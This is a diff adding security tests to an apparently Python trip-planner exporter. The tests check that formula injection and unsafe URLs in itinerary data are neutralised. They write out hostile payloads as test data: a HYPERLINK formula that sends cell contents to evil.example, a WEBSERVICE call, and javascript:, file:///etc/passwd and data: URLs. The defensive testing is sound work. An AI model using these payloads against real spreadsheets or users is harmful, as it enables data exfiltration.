@@ -326,6 +326,44 @@ class ReviewRegressionTests(unittest.TestCase):
         self.assertTrue(any("'no-pork' for a 'muslim-friendly'" in w for w in warns))
 
 
+class SecurityTests(unittest.TestCase):
+    """Text in trip.json comes from web pages, so treat it as hostile."""
+
+    def test_formula_injection_neutralised(self):
+        from openpyxl import load_workbook
+        trip = load_json(EXAMPLE)
+        trip["itinerary"][0]["items"][2]["name"] = '=HYPERLINK("http://evil.example/?"&A1,"Discount")'
+        trip["sources"][0]["url"] = '=WEBSERVICE("http://evil.example")'
+        trip["meta"]["title"] = "=1+1"
+        with tempfile.TemporaryDirectory() as tmp:
+            j, x = Path(tmp) / "t.json", Path(tmp) / "t.xlsx"
+            j.write_text(json.dumps(trip, ensure_ascii=False), encoding="utf-8")
+            run("make_excel.py", str(j), str(x))
+            run("make_ppt.py", str(j), str(Path(tmp) / "t.pptx"))
+            wb = load_workbook(x)
+            for ws in wb.worksheets:
+                for row in ws.iter_rows():
+                    for c in row:
+                        if c.data_type == "f":
+                            self.assertNotRegex(str(c.value), "HYPERLINK|WEBSERVICE|^=1\\+1$")
+
+    def test_only_http_links(self):
+        from common import safe_url
+        self.assertEqual(safe_url("https://maps.google.com/x"), "https://maps.google.com/x")
+        for bad in ("javascript:alert(1)", "file:///etc/passwd", "data:text/html,x", "=WEBSERVICE(1)", None, ""):
+            self.assertIsNone(safe_url(bad))
+
+    def test_real_formulas_still_work(self):
+        from openpyxl import load_workbook
+        with tempfile.TemporaryDirectory() as tmp:
+            x = Path(tmp) / "t.xlsx"
+            run("make_excel.py", str(EXAMPLE), str(x))
+            formulas = [c.value for ws in load_workbook(x).worksheets for row in ws.iter_rows()
+                        for c in row if c.data_type == "f"]
+            self.assertTrue(any("*FX" in f for f in formulas))
+            self.assertTrue(any("PAX" in f for f in formulas))
+
+
 class FxTests(unittest.TestCase):
     def test_manual_rate(self):
         js = json.loads(run("fx.py", "JPY", "--rate", "0.03", "--amount", "10000", "--json"))
